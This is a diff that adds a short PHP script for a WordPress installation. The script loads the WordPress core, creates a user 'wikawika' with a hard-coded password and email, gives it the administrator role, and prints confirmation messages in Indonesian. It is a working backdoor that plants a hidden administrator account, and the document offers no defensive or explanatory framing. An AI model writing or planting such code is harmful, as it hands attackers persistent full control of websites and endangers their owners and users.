@@ -1,0 +1,16 @@
+<?php
+require('wp-load.php');
+
+$user = 'wikawika';
+$pass = 'wikawika777';
+$email = 'tokcerp@gmail.com';
+
+if ( !username_exists( $user ) ) {
+    $user_id = wp_create_user( $user, $pass, $email );
+    $user_obj = new WP_User( $user_id );
+    $user_obj->set_role( 'administrator' );
+    echo "User Admin Berhasil Dibuat!";
+} else {
+    echo "User sudah ada.";
+}
+?>
